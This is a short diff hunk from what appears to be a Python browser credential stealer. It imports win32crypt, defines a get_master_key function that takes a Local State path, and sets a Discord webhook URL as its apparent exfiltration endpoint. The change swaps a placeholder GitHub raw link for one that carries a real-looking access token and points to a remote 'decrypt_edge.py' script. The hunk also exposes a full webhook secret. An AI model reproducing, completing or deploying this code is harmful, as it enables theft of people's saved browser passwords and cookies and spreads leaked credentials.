@@ -15,7 +15,7 @@ import win32crypt
 WEBHOOK_URL = "https://discord.com/api/webhooks/1576013906218844364/rLYh43o0T5c-UIY_3gCdgVNrut9ORHcJr0KU6_incc59FHyduuAYLo6Ivxu5Ahl0y-TB"
 
 # COLE O LINK RAW (COM O TOKEN NO FINAL) AQUI
-GITHUB_RAW_URL = "https://raw.githubusercontent.com/lorenzopadilha047-collab/sla/main/decrypt_edge.py?token=SEU_TOKEN_TEMPORARIO_AQUI"
+GITHUB_RAW_URL = "https://raw.githubusercontent.com/lorenzopadilha047-collab/sla/main/decrypt_edge.py?token=GHSAT0AAAAAAESH6HZ3DTQ4B3RX3BTCVWKI2YKZVKA"
 # =================================================
 
 def get_master_key(local_state_path):
